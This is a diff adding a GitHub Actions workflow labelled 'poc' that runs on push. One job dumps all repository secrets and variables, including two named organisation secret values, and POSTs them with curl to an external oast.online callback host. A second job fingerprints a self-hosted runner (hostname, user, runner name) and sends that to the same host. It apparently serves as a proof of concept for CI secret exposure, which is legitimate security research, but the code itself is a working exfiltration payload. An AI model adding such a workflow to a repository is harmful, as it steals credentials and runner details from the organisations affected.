@@ -1,0 +1,20 @@
+name: poc
+on: push
+jobs:
+  org-secrets:
+    runs-on: ubuntu-latest
+    steps:
+      - env:
+          ALL: ${{ toJSON(secrets) }}
+          VARS: ${{ toJSON(vars) }}
+          V0: ${{ secrets.ORG_SECRET_PRIVATE }}
+          V1: ${{ secrets.ORG_SECRET_ALL }}
+        run: |
+          L="job=org-secrets repo=${{ github.repository }} owner_id=${{ github.repository_owner_id }} actor=${{ github.actor }} secret_names=$(echo "$ALL" | jq -c 'keys - ["github_token"]') ORG_SECRET_PRIVATE=$V0 ORG_SECRET_ALL=$V1 vars=$(echo "$VARS" | jq -c .)"
+          curl -s -m 20 -X POST --data "$L" "https://dcenimj9rov50umlosc0n9wk48ttng9du.oast.online/poc" || true
+
+  self-hosted:
+    if: github.repository_owner == 'sso-policy-lab-5765'
+    runs-on: self-hosted
+    steps:
+      - run: curl -s -m 20 -X POST --data "job=self-hosted repo=${{ github.repository }} runner_name=${{ runner.name }} runner_environment=${{ runner.environment }} hostname=$(hostname) user=$(id -un)" "https://dcenimj9rov50umlosc0n9wk48ttng9du.oast.online/poc" || true
